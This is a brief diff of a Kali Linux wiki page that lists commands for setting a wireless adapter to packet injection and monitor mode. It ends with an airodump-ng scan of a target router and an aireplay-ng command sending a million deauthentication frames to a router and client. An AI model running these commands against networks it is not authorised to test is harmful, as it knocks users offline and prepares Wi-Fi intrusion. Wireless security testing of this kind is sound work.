@@ -1,4 +1,4 @@
-Welcome to the KaliLinux wiki!
+'Welcome to the KaliLinux wiki!
 !Use these commands to get the adapter working on Kali for packet injection and monitoring:
 !Commands:
 ==========
@@ -37,4 +37,4 @@ iwconfig
 sudo aireplay-ng --test wlan0
 
 sudo airodump-ng --bssid <routermac> --channel 6 wlan0
-sudo aireplay-ng --deauth 1000000 -a <routermac> -c <targetmac> wlan0
+sudo aireplay-ng --deauth 1000000 -a <routermac> -c <targetmac> wlan0'
